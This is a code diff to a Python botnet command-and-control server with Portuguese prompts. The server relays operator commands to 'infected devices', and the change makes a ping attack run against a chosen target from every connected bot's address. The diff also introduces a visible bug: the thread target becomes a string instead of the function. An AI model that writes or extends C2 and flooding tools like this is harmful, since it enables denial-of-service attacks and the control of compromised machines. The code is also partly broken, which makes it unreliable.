@@ -37,7 +37,7 @@ def main():
     print(f"Servidor de comando e controle iniciado em {host}:{port}")
 
     #Thread para aceitar conexões
-    threading.Thread(target=aceitarConexoes, args=(server,)).start()
+    threading.Thread(target="aceitarConexoes", args=(server,)).start()
 
     while True:
         comando = input("Digite o comando para enviar aos dispositivos infectados: ")
@@ -56,11 +56,13 @@ def main():
             count = int(input("Digite o número de pacotes de ping a serem enviados: "))
             interval = float(input("Digite o intervalo entre os pacotes de ping (em segundos): "))
             timeout = float(input("Digite o tempo limite para cada pacote de ping (em segundos): "))
-            try:
-                resposta = ping(alvo, count=count, interval=interval, timeout=timeout)
-                print(f"Ping para {alvo}: {resposta.packets_received}/{resposta.packets_sent} pacotes recebidos, tempo médio de resposta: {resposta.avg_rtt} ms")
-            except:
-                print(f"Erro ao enviar ping para {alvo}")
+            for addr in enderecos:
+                try:
+                    resposta = ping(alvo, count=count, interval=interval, source=addr[0], timeout=timeout)
+                    print(f"Ping para {alvo}: {resposta.packets_received}/{resposta.packets_sent} pacotes recebidos, tempo médio de resposta: {resposta.avg_rtt} ms")
+                except:
+                    print(f"Erro ao enviar ping para {alvo}")
+                    break
         for conn in conexoes:
             try:
                 conn.send(comando.encode())
